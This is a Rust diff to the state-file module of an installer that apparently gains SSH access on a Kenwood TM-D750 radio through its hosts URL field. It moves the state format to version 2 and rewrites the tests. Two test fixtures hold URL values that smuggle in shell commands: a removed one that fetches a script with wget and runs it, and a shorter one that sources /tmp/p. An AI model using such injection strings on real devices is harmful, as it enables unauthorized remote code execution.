@@ -1,11 +1,12 @@
 //! The installer state file.
 //!
 //! The state records what the installer wrote to the radio: the radio
-//! identity, the key path, the original URL fields, the payload, the backup
-//! and installed files, the original password file, and the host key
-//! fingerprint. It is JSON with a version number. Saving is atomic (a unique
-//! temporary file in the same directory is renamed into place), the file mode
-//! is 600 on Unix, and the state directory is created with mode 700.
+//! identity, the key path, the original URL and where it belongs, the payload,
+//! the backup and installed files, the original password file, and the host key
+//! fingerprint. It is JSON with a version number; [`State::load`] reads version
+//! 1 too. Saving is atomic (a unique temporary file in the same directory is
+//! renamed into place), the file mode is 600 on Unix, and the state directory
+//! is created with mode 700.
 
 use std::fs::{self, DirBuilder, OpenOptions};
 use std::io::{ErrorKind, Write as _};
@@ -13,10 +14,13 @@ use std::net::Ipv4Addr;
 use std::path::{Path, PathBuf};
 use std::sync::atomic::{AtomicU64, Ordering};
 
+use kenwood_tmd750::{Change, Identity};
 use serde::{Deserialize, Serialize};
+use serde_json::{Map, Value, json};
 
 use crate::error::{Error, Result};
-use crate::url::field_problem;
+use crate::key::SshKey;
+use crate::url::{UrlSlot, factory_url, field_problem, is_payload};
 
 /// The version field read before the full state shape.
 #[derive(Deserialize)]
@@ -40,6 +44,30 @@ pub struct RadioRecord {
     pub mac: Option<String>,
 }
 
+/// The reflector hosts URL that an install replaced.
+#[derive(Debug, Clone, PartialEq, Eq, Serialize, Deserialize)]
+pub struct UrlRecord {
+    /// Where the radio keeps the URL.
+    #[serde(flatten)]
+    pub slot: UrlSlot,
+    /// The URL from before the install.
+    pub original: String,
+    /// The payload that the radio can hold. `None` once the original URL is
+    /// back.
+    pub payload: Option<String>,
+}
+
+impl UrlRecord {
+    /// The change that puts the original URL back.
+    ///
+    /// # Errors
+    ///
+    /// Returns [`Error::Value`] when the radio does not take it.
+    pub fn put_back(&self) -> Result<Change> {
+        self.slot.change(&self.original)
+    }
+}
+
 /// What the installer wrote to the radio.
 #[derive(Debug, Clone, PartialEq, Eq, Serialize, Deserialize)]
 #[non_exhaustive]
@@ -57,12 +85,12 @@ pub struct State {
     pub ssh_port: Option<u16>,
     /// The public SSH key line installed on the radio.
     pub public_key: String,
-    /// The original text of the primary URL field.
-    pub original_primary_field: String,
-    /// The original text of the three URL copies.
-    pub original_copies: [String; 3],
-    /// The payload that was written to the URL field, when known.
-    pub injected_payload: Option<String>,
+    /// The reflector hosts URL.
+    pub url: UrlRecord,
+    /// The backup with the old URLs of three other host lists of the radio,
+    /// where version 0.1.1 left its payload as well. It has no effect there.
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub other_lists_backup: Option<String>,
     /// Backup files saved on the laptop.
     pub backup_files: Vec<String>,
     /// Files installed on the radio.
@@ -79,7 +107,7 @@ pub struct State {
 
 impl State {
     /// The state format version written by this build.
-    pub const VERSION: u32 = 1;
+    pub const VERSION: u32 = 2;
 
     /// The state file path inside a state directory.
     #[must_use]
@@ -88,6 +116,9 @@ impl State {
     }
 
     /// Load the state from a state file path, usually [`State::path`].
+    ///
+    /// A file of version 1 names no profile and no number. It means URL 1 of PM
+    /// Off, the only one that version 0.1.1 wrote.
     ///
     /// # Errors
     ///
@@ -112,25 +143,25 @@ impl State {
                 });
             }
         };
-        let version: VersionOnly =
-            serde_json::from_str(&text).map_err(|source| Error::JsonPath {
-                action: "could not parse state file".to_owned(),
-                path: path.to_path_buf(),
-                source,
-            })?;
-        if version.version != Self::VERSION {
-            return Err(Error::State(format!(
-                "unsupported state version {} in {} (expected {})",
-                version.version,
-                path.display(),
-                Self::VERSION
-            )));
-        }
-        let state: Self = serde_json::from_str(&text).map_err(|source| Error::JsonPath {
+        let unreadable = |source| Error::JsonPath {
             action: "could not parse state file".to_owned(),
             path: path.to_path_buf(),
             source,
-        })?;
+        };
+        let VersionOnly { version } = serde_json::from_str(&text).map_err(unreadable)?;
+        let state: Self = match version {
+            1 => serde_json::from_str(&text)
+                .and_then(|state| serde_json::from_value(from_version_1(state)))
+                .map_err(unreadable)?,
+            Self::VERSION => serde_json::from_str(&text).map_err(unreadable)?,
+            _ => {
+                return Err(Error::State(format!(
+                    "unsupported state version {version} in {} (expected {})",
+                    path.display(),
+                    Self::VERSION
+                )));
+            }
+        };
         state.validate()?;
         Ok(state)
     }
@@ -200,8 +231,8 @@ impl State {
     /// # Errors
     ///
     /// Returns [`Error::State`] when the version is not [`State::VERSION`],
-    /// `ssh_port` is zero, a URL field is too long or not printable ASCII, the
-    /// key path is not valid UTF-8, or the public key is empty.
+    /// `ssh_port` is zero, a URL is too long or not printable ASCII, the key
+    /// path is not valid UTF-8, or the public key is empty.
     pub fn validate(&self) -> Result<()> {
         if self.version != Self::VERSION {
             return Err(Error::State(format!(
@@ -215,12 +246,9 @@ impl State {
                 "ssh_port must be between 1 and 65535".to_owned(),
             ));
         }
-        validate_field("original_primary_field", &self.original_primary_field)?;
-        for (index, copy) in self.original_copies.iter().enumerate() {
-            validate_field(&format!("original_copies[{index}]"), copy)?;
-        }
-        if let Some(payload) = &self.injected_payload {
-            validate_field("injected_payload", payload)?;
+        validate_field("url.original", &self.url.original)?;
+        if let Some(payload) = &self.url.payload {
+            validate_field("url.payload", payload)?;
         }
         if self.key_path.to_str().is_none() {
             return Err(Error::State(format!(
@@ -234,36 +262,38 @@ impl State {
         Ok(())
     }
 
-    /// Create a new state for an install.
+    /// The state of an install that begins on `radio`.
     ///
-    /// `injected_payload` is the payload written to the URL field. The
-    /// original URL fields and the payload must fit the 96-byte printable
-    /// ASCII field.
+    /// The radio's IPv4 and MAC address and the backups come from `previous`,
+    /// the state of an earlier install. What that one installed is left out,
+    /// because this install does it again.
     ///
     /// # Errors
     ///
-    /// Returns [`Error::State`] when an original URL field or the payload is
-    /// longer than 96 bytes or contains a byte that is not printable ASCII,
-    /// the key path is not valid UTF-8, or the public key is empty.
-    pub fn new(
-        radio: RadioRecord,
-        key_path: PathBuf,
-        public_key: String,
-        original_primary_field: String,
-        original_copies: [String; 3],
-        injected_payload: String,
+    /// Returns the errors of [`Self::validate`].
+    pub fn begin(
+        previous: Option<&Self>,
+        radio: &Identity,
+        key: &SshKey,
+        ssh_port: u16,
+        url: UrlRecord,
     ) -> Result<Self> {
         let state = Self {
             version: Self::VERSION,
             installed_at: timestamp(),
-            radio,
-            key_path,
-            ssh_port: None,
-            public_key,
-            original_primary_field,
-            original_copies,
-            injected_payload: Some(injected_payload),
-            backup_files: Vec::new(),
+            radio: RadioRecord {
+                model: radio.model.to_string(),
+                firmware: radio.firmware.to_string(),
+                radio_type: radio.radio_type.to_string(),
+                ip: previous.and_then(|state| state.radio.ip),
+                mac: previous.and_then(|state| state.radio.mac.clone()),
+            },
+            key_path: key.private_path.clone(),
+            ssh_port: Some(ssh_port),
+            public_key: key.public_key.clone(),
+            url,
+            other_lists_backup: previous.and_then(|state| state.other_lists_backup.clone()),
+            backup_files: previous.map_or_else(Vec::new, |state| state.backup_files.clone()),
             installed_files: Vec::new(),
             p19_backup_dir: None,
             original_passwd: None,
@@ -274,25 +304,10 @@ impl State {
         Ok(state)
     }
 
-    /// Reset the per-install fields before a reinstall.
-    ///
-    /// The radio identity, key path, public key, original URL fields, SSH
-    /// port, and backup history are kept. The install timestamp and the
-    /// per-install file lists, backup directory, original password file, and
-    /// host key fingerprint are cleared.
-    pub fn reset_for_install(&mut self) {
-        self.installed_at = timestamp();
-        self.installed_files.clear();
-        self.added_files.clear();
-        self.p19_backup_dir = None;
-        self.original_passwd = None;
-        self.host_key_fingerprint = None;
-    }
-
     /// Clear the per-install fields after an uninstall.
     ///
-    /// The radio identity, key path, public key, original URL fields, and
-    /// backup history are kept.
+    /// The radio identity, key path, public key, original URL, and backup
+    /// history are kept.
     pub fn clear_install_fields(&mut self) {
         self.installed_files.clear();
         self.added_files.clear();
@@ -300,6 +315,88 @@ impl State {
         self.original_passwd = None;
         self.host_key_fingerprint = None;
     }
+}
+
+/// Give a state of version 1 the shape of version 2.
+///
+/// As long as it names a payload, or the original was a payload, the URLs of
+/// three other host lists hold that payload too. The old ones are in the backup
+/// of the first URL write after the last restore.
+fn from_version_1(mut state: Map<String, Value>) -> Value {
+    let original = state.remove("original_primary_field").unwrap_or_default();
+    let original_text = original.as_str().map(str::to_owned);
+    let original_is_payload = original_text.as_deref().is_some_and(is_payload);
+    // Version 0.1.1 took what an unknown install had left for the original.
+    let original = if original_is_payload {
+        factory_url().into()
+    } else {
+        original
+    };
+    let mut payload = state.remove("injected_payload").unwrap_or_default();
+    if original_is_payload && payload.is_null() {
+        payload = original_text.unwrap_or_default().into();
+    }
+    if !payload.is_null() || original_is_payload {
+        let backups = state.get("backup_files").and_then(Value::as_array);
+        let is = |file: &Value, kind| {
+            file.as_str().is_some_and(|path| {
+                let name = path.rsplit(['/', '\\']).next().unwrap_or(path);
+                name.contains(kind)
+            })
+        };
+        let first_write = backups.and_then(|files| {
+            let events: Vec<&Value> = files
+                .iter()
+                .filter(|file| is(file, "url-write-") || is(file, "url-restore-"))
+                .collect();
+            let last = *events.last()?;
+            if is(last, "url-restore-") {
+                let last_restore = events.iter().rposition(|file| is(file, "url-restore-"))?;
+                let start = events
+                    .iter()
+                    .take(last_restore)
+                    .enumerate()
+                    .filter(|(_, file)| is(file, "url-restore-"))
+                    .map(|(index, _)| index)
+                    .next_back()
+                    .map_or(0, |index| index + 1);
+                events
+                    .iter()
+                    .skip(start)
+                    .take(last_restore - start)
+                    .find(|file| is(file, "url-write-"))
+                    .copied()
+            } else {
+                let start = events
+                    .iter()
+                    .rposition(|file| is(file, "url-restore-"))
+                    .map_or(0, |index| index + 1);
+                events
+                    .iter()
+                    .skip(start)
+                    .find(|file| is(file, "url-write-"))
+                    .copied()
+            }
+        });
+        if let Some(first_write) = first_write {
+            let _none = state.insert("other_lists_backup".to_owned(), first_write.clone());
+        }
+    }
+    let url = json!({
+        "profile": "PM Off",
+        "number": 1,
+        "original": original,
+        "payload": payload,
+    });
+    let _none = state.insert("url".to_owned(), url);
+    let _version_1 = state.insert("version".to_owned(), State::VERSION.into());
+    Value::Object(state)
+}
+
+/// The directory for backup files inside a state directory.
+#[must_use]
+pub fn backups_dir(dir: &Path) -> PathBuf {
+    dir.join("backups")
 }
 
 /// Create a state directory with mode 700 on Unix when it is missing.
@@ -416,39 +513,81 @@ fn sync_parent(path: &Path) {
 }
 
 #[cfg(test)]
-mod tests {
+pub(crate) mod tests {
     #[cfg(unix)]
     use std::os::unix::fs::PermissionsExt as _;
 
     use super::*;
     use crate::url::URL_FIELD_LEN;
+    use kenwood_tmd750::Profile;
+    use kenwood_tmd750::types::{FirmwareIdentity, RadioModel, RadioType};
     use tempfile::tempdir;
 
-    fn radio() -> RadioRecord {
-        RadioRecord {
-            model: "TM-D750".to_owned(),
-            firmware: "1.02".to_owned(),
-            radio_type: "K,2,1".to_owned(),
-            ip: Some(Ipv4Addr::new(192, 168, 1, 42)),
-            mac: Some("aa:bb:cc:dd:ee:ff".to_owned()),
-        }
+    const URL: &str = "http://xlx.example/xlx_hostfile.txt";
+
+    /// Begin an install that replaces `original` with `payload`.
+    fn begin(previous: Option<&State>, original: &str, payload: &str) -> Result<State> {
+        let radio = Identity {
+            model: RadioModel::TmD750,
+            firmware: FirmwareIdentity::new("1.02").unwrap(),
+            radio_type: RadioType::new("K,2,1").unwrap(),
+        };
+        let key = SshKey {
+            private_path: PathBuf::from("/tmp/tmd750-linux_ed25519"),
+            public_path: PathBuf::from("/tmp/tmd750-linux_ed25519.pub"),
+            public_key: "ssh-ed25519 AAAA test tmd750-linux".to_owned(),
+            fingerprint: "SHA256:key".to_owned(),
+        };
+        let url = UrlRecord {
+            slot: UrlSlot::new(Profile::Pm1, 2).unwrap(),
+            original: original.to_owned(),
+            payload: Some(payload.to_owned()),
+        };
+        State::begin(previous, &radio, &key, 22, url)
     }
 
-    fn sample_state() -> State {
-        State::new(
-            radio(),
-            PathBuf::from("/tmp/tmd750-linux_ed25519"),
-            "ssh-ed25519 AAAA test tmd750-linux".to_owned(),
-            "http://xlx.example/xlx_hostfile.txt".to_owned(),
-            [
-                "http://xlx.example/xlx_hostfile.txt".to_owned(),
-                "http://xlx.example/xlx_hostfile.txt".to_owned(),
-                "http://xlx.example/xlx_hostfile.txt".to_owned(),
-            ],
-            "http://192.168.1.10:8000/x;wget -qO /tmp/p http://192.168.1.10:8000/p;. /tmp/p"
-                .to_owned(),
-        )
-        .unwrap()
+    /// The state of an install that has just begun.
+    pub(crate) fn sample_state() -> State {
+        begin(None, URL, "payload").unwrap()
+    }
+
+    /// A state file of version 0.1.1.
+    fn version_1(payload: &Value, backups: &[&str]) -> String {
+        version_1_with_original(URL, payload, backups)
+    }
+
+    /// A state file of version 0.1.1 with an explicit original URL field.
+    fn version_1_with_original(original: &str, payload: &Value, backups: &[&str]) -> String {
+        json!({
+            "version": 1,
+            "installed_at": "20261225T170304Z",
+            "radio": {
+                "model": "TM-D750",
+                "firmware": "1.03",
+                "radio_type": "K,2,1",
+                "ip": "192.168.1.42",
+                "mac": null
+            },
+            "key_path": "/tmp/key",
+            "public_key": "ssh-ed25519 AAAA",
+            "original_primary_field": original,
+            "original_copies": ["a", "b", "c"],
+            "injected_payload": payload,
+            "backup_files": backups,
+            "installed_files": ["/etc/dropbear/dropbear"],
+            "p19_backup_dir": null,
+            "original_passwd": null,
+            "added_files": [],
+            "host_key_fingerprint": null
+        })
+        .to_string()
+    }
+
+    fn load_text(text: &str) -> Result<State> {
+        let dir = tempdir().unwrap();
+        let path = State::path(dir.path());
+        fs::write(&path, text).unwrap();
+        State::load(&path)
     }
 
     fn temp_files(dir: &Path) -> Vec<String> {
@@ -489,104 +628,68 @@ mod tests {
     }
 
     #[test]
-    fn new_sets_defaults() {
+    fn a_first_install_has_only_its_own_entries() {
         let state = sample_state();
-        assert_eq!(state.version, State::VERSION, "version");
-        assert_eq!(State::VERSION, 1, "version is 1");
+        assert_eq!(state.version, 2, "version");
         assert!(!state.installed_at.is_empty(), "installed_at is set");
-        assert_eq!(state.radio, radio(), "radio record");
+        assert_eq!(state.radio.model, "TM-D750", "model");
+        assert_eq!(state.radio.firmware, "1.02", "firmware");
+        assert_eq!(state.radio.radio_type, "K,2,1", "radio type");
+        assert_eq!(state.radio.ip, None, "no address yet");
         assert_eq!(
             state.key_path,
             PathBuf::from("/tmp/tmd750-linux_ed25519"),
             "key path"
         );
-        assert_eq!(state.ssh_port, None, "no SSH port recorded yet");
-        assert_eq!(
-            state.original_primary_field, "http://xlx.example/xlx_hostfile.txt",
-            "original primary field"
-        );
-        assert_eq!(
-            state.original_copies,
-            [
-                "http://xlx.example/xlx_hostfile.txt".to_owned(),
-                "http://xlx.example/xlx_hostfile.txt".to_owned(),
-                "http://xlx.example/xlx_hostfile.txt".to_owned(),
-            ],
-            "original copies"
-        );
-        assert!(
-            state.injected_payload.is_some(),
-            "injected payload is recorded"
-        );
+        assert_eq!(state.ssh_port, Some(22), "SSH port");
+        assert_eq!(state.url.original, URL, "original URL");
+        assert_eq!(state.url.payload.as_deref(), Some("payload"), "payload");
+        assert_eq!(state.other_lists_backup, None, "no other lists");
         assert!(state.backup_files.is_empty(), "no backups yet");
         assert!(state.installed_files.is_empty(), "no installed files yet");
-        assert_eq!(state.p19_backup_dir, None, "no p19 backup yet");
-        assert_eq!(state.original_passwd, None, "no original passwd yet");
-        assert!(state.added_files.is_empty(), "no added files yet");
-        assert_eq!(state.host_key_fingerprint, None, "no fingerprint yet");
     }
 
     #[test]
-    fn new_rejects_fields_that_do_not_fit() {
-        let too_long = "x".repeat(URL_FIELD_LEN + 1);
-        let error = State::new(
-            radio(),
-            PathBuf::from("/tmp/key"),
-            "ssh-ed25519 AAAA".to_owned(),
-            too_long,
-            [String::new(), String::new(), String::new()],
-            "payload".to_owned(),
-        )
-        .unwrap_err();
-        assert!(
-            matches!(&error, Error::State(_)),
-            "long primary field is rejected: {error}"
-        );
-        let error = State::new(
-            radio(),
-            PathBuf::from("/tmp/key"),
-            "ssh-ed25519 AAAA".to_owned(),
-            String::new(),
-            [String::new(), "bad\u{7f}".to_owned(), String::new()],
-            "payload".to_owned(),
-        )
-        .unwrap_err();
-        assert!(
-            matches!(&error, Error::State(_)),
-            "non-printable copy is rejected: {error}"
-        );
-        let error = State::new(
-            radio(),
-            PathBuf::from("/tmp/key"),
-            "ssh-ed25519 AAAA".to_owned(),
-            String::new(),
-            [String::new(), String::new(), String::new()],
-            "bad\u{e9}".to_owned(),
-        )
-        .unwrap_err();
-        assert!(
-            matches!(&error, Error::State(_)),
-            "non-printable payload is rejected: {error}"
-        );
+    fn a_later_install_keeps_only_the_addresses_and_the_backups() {
+        let mut previous = sample_state();
+        previous.radio.ip = Some(Ipv4Addr::new(192, 168, 1, 42));
+        previous.radio.mac = Some("aa:bb:cc:dd:ee:ff".to_owned());
+        previous.backup_files.push("old.d750".to_owned());
+        previous.other_lists_backup = Some("old.d750".to_owned());
+        previous.installed_files.push("/etc/old".to_owned());
+        previous.added_files.push("/etc/shadow".to_owned());
+        previous.p19_backup_dir = Some("/etc/dropbear.backup-old".to_owned());
+        previous.original_passwd = Some("old".to_owned());
+        previous.host_key_fingerprint = Some("SHA256:old".to_owned());
+
+        let mut expected = begin(None, "http://other.example/", "other payload").unwrap();
+        expected.radio.clone_from(&previous.radio);
+        expected.backup_files.clone_from(&previous.backup_files);
+        expected.other_lists_backup = Some("old.d750".to_owned());
+
+        let mut state = begin(Some(&previous), "http://other.example/", "other payload").unwrap();
+        state.installed_at.clone_from(&expected.installed_at);
+        assert_eq!(state, expected, "the rest begins anew");
     }
 
     #[test]
-    fn new_accepts_exactly_96_bytes() {
-        let field = "x".repeat(URL_FIELD_LEN);
-        let state = State::new(
-            radio(),
-            PathBuf::from("/tmp/key"),
-            "ssh-ed25519 AAAA".to_owned(),
-            field.clone(),
-            [field.clone(), field.clone(), field.clone()],
-            field,
-        )
-        .unwrap();
-        assert_eq!(
-            state.original_primary_field.len(),
-            URL_FIELD_LEN,
-            "exactly 96 bytes fits"
+    fn a_url_has_to_fit_the_radio() {
+        let longest = "x".repeat(URL_FIELD_LEN);
+        assert!(
+            begin(None, &longest, &longest).is_ok(),
+            "exactly 96 bytes fit"
         );
+        for (original, payload, name) in [
+            (format!("{longest}x"), "payload", "url.original"),
+            ("bad\u{7f}".to_owned(), "payload", "url.original"),
+            (URL.to_owned(), "bad\u{e9}", "url.payload"),
+        ] {
+            let error = begin(None, &original, payload).unwrap_err();
+            assert!(
+                matches!(&error, Error::State(text) if text.starts_with(name)),
+                "{name} is rejected: {error}"
+            );
+        }
     }
 
     #[test]
@@ -668,17 +771,15 @@ mod tests {
             matches!(&error, Error::State(_)),
             "missing state file is a state error: {error}"
         );
-        let mut state = sample_state();
-        state.version = 2;
-        fs::write(&path, serde_json::to_string_pretty(&state).unwrap()).unwrap();
+        fs::write(&path, r#"{"version": 3, "renamed": true}"#).unwrap();
         let error = State::load(&path).unwrap_err();
         assert!(
             matches!(&error, Error::State(_)),
             "wrong version is a state error: {error}"
         );
         assert!(
-            error.to_string().contains("unsupported state version 2"),
-            "wrong version is named: {error}"
+            error.to_string().contains("unsupported state version 3"),
+            "wrong version is named before the full shape: {error}"
         );
         fs::write(&path, "not json").unwrap();
         let error = State::load(&path).unwrap_err();
@@ -689,54 +790,28 @@ mod tests {
     }
 
     #[test]
-    fn version_two_with_a_changed_shape_reports_the_version() {
-        let dir = tempdir().unwrap();
-        let path = State::path(dir.path());
-        fs::write(&path, r#"{"version": 2, "renamed": true}"#).unwrap();
-        let error = State::load(&path).unwrap_err();
-        assert!(
-            matches!(&error, Error::State(_)),
-            "version 2 is a state error: {error}"
-        );
-        assert!(
-            error.to_string().contains("unsupported state version 2"),
-            "version 2 is named before the full shape: {error}"
-        );
-    }
-
-    #[test]
     fn load_rejects_zero_ssh_port_and_invalid_fields() {
-        let dir = tempdir().unwrap();
-        let path = State::path(dir.path());
         let mut state = sample_state();
         state.ssh_port = Some(0);
-        fs::write(&path, serde_json::to_string_pretty(&state).unwrap()).unwrap();
-        let error = State::load(&path).unwrap_err();
+        let error = load_text(&serde_json::to_string(&state).unwrap()).unwrap_err();
         assert!(
             matches!(&error, Error::State(_)),
             "zero ssh_port is rejected on load: {error}"
         );
 
         let mut state = sample_state();
-        state.original_copies[1] = "bad\u{7f}".to_owned();
-        fs::write(&path, serde_json::to_string_pretty(&state).unwrap()).unwrap();
-        let error = State::load(&path).unwrap_err();
+        state.url.original = "bad\u{7f}".to_owned();
+        let error = load_text(&serde_json::to_string(&state).unwrap()).unwrap_err();
         assert!(
-            matches!(&error, Error::State(_)),
-            "invalid copy is rejected on load: {error}"
-        );
-        assert!(
-            error.to_string().contains("original_copies[1]"),
-            "the failing copy index is named: {error}"
+            matches!(&error, Error::State(text) if text.contains("url.original")),
+            "an invalid URL is named: {error}"
         );
     }
 
     #[test]
     fn load_reads_the_documented_field_names() {
-        let dir = tempdir().unwrap();
-        let path = State::path(dir.path());
         let json = r#"{
-            "version": 1,
+            "version": 2,
             "installed_at": "20261225T170304Z",
             "radio": {
                 "model": "TM-D750",
@@ -746,10 +821,14 @@ mod tests {
                 "mac": null
             },
             "key_path": "/tmp/key",
+            "ssh_port": 22,
             "public_key": "ssh-ed25519 AAAA",
-            "original_primary_field": "http://xlx.example/xlx_hostfile.txt",
-            "original_copies": ["a", "b", "c"],
-            "injected_payload": null,
+            "url": {
+                "profile": "PM1",
+                "number": 2,
+                "original": "http://xlx.example/xlx_hostfile.txt",
+                "payload": null
+            },
             "backup_files": [],
             "installed_files": [],
             "p19_backup_dir": null,
@@ -758,9 +837,7 @@ mod tests {
             "host_key_fingerprint": null,
             "unknown_field": true
         }"#;
-        fs::write(&path, json).unwrap();
-        let state = State::load(&path).unwrap();
-        assert_eq!(state.version, 1, "version");
+        let state = load_text(json).unwrap();
         assert_eq!(state.installed_at, "20261225T170304Z", "installed_at");
         assert_eq!(state.radio.firmware, "1.03", "firmware");
         assert_eq!(
@@ -769,35 +846,73 @@ mod tests {
             "radio ip"
         );
         assert_eq!(state.radio.mac, None, "radio mac");
-        assert_eq!(state.original_copies, ["a", "b", "c"], "copies");
-        assert_eq!(state.injected_payload, None, "injected payload");
-        assert_eq!(state.ssh_port, None, "old state without ssh_port loads");
+        let url = UrlRecord {
+            slot: UrlSlot::new(Profile::Pm1, 2).unwrap(),
+            original: URL.to_owned(),
+            payload: None,
+        };
+        assert_eq!(state.url, url, "URL");
     }
 
     #[test]
-    fn reset_for_install_clears_per_install_fields() {
-        let mut state = sample_state();
-        state
-            .installed_files
-            .push("/etc/dropbear/dropbear".to_owned());
-        state.added_files.push("/etc/shadow".to_owned());
-        state.p19_backup_dir = Some("/etc/dropbear.backup-old".to_owned());
-        state.original_passwd = Some("root:x:0:0:root:/home/root:/bin/sh\n".to_owned());
-        state.host_key_fingerprint = Some("SHA256:old".to_owned());
-        state.backup_files.push("backup.d750".to_owned());
-
-        state.reset_for_install();
-
-        assert!(state.installed_files.is_empty(), "installed files cleared");
-        assert!(state.added_files.is_empty(), "added files cleared");
-        assert_eq!(state.p19_backup_dir, None, "backup dir cleared");
-        assert_eq!(state.original_passwd, None, "original passwd cleared");
-        assert_eq!(state.host_key_fingerprint, None, "fingerprint cleared");
+    fn version_1_means_the_first_url_of_pm_off() {
+        let text = version_1(&Value::Null, &["url-write-1.d750", "url-restore-1.d750"]);
+        let state = load_text(&text).unwrap();
+        let url = UrlRecord {
+            slot: UrlSlot::new(Profile::PmOff, 1).unwrap(),
+            original: URL.to_owned(),
+            payload: None,
+        };
+        assert_eq!(state.url, url, "URL 1 of PM Off");
+        assert_eq!(state.version, State::VERSION, "it is saved as version 2");
+        assert_eq!(state.ssh_port, None, "a file without ssh_port loads");
+        assert_eq!(state.installed_files, ["/etc/dropbear/dropbear"], "files");
         assert_eq!(
-            state.backup_files,
-            vec!["backup.d750".to_owned()],
-            "backup history kept"
+            state.other_lists_backup, None,
+            "a restored radio has no payload in its other lists"
         );
+    }
+
+    #[test]
+    fn version_1_with_a_payload_as_original_keeps_it_to_restore() {
+        let payload = "'http://old.example/x';. /tmp/p";
+        let backups = [
+            "/tmp/url-restore-state/url-write-1.d750",
+            "/tmp/url-restore-state/url-restore-1.d750",
+        ];
+        let text = version_1_with_original(payload, &Value::Null, &backups);
+        let state = load_text(&text).unwrap();
+        assert_eq!(state.url.original, factory_url(), "the factory URL");
+        assert_eq!(
+            state.url.payload.as_deref(),
+            Some(payload),
+            "the radio still holds the old payload"
+        );
+        assert_eq!(
+            state.other_lists_backup.as_deref(),
+            Some("/tmp/url-restore-state/url-write-1.d750"),
+            "the backup before the last restore"
+        );
+    }
+
+    #[test]
+    fn version_1_with_a_payload_names_the_backup_of_the_other_lists() {
+        let backups = [
+            "settings-1.d750",
+            "url-write-1.d750",
+            "url-restore-1.d750",
+            "url-write-2.d750",
+            "url-write-3.d750",
+        ];
+        let state = load_text(&version_1(&json!("payload"), &backups)).unwrap();
+        assert_eq!(state.url.payload.as_deref(), Some("payload"), "payload");
+        assert_eq!(
+            state.other_lists_backup.as_deref(),
+            Some("url-write-2.d750"),
+            "the first write after the last restore"
+        );
+        let saved = serde_json::to_string(&state).unwrap();
+        assert_eq!(load_text(&saved).unwrap(), state, "kept in version 2");
     }
 
     #[test]
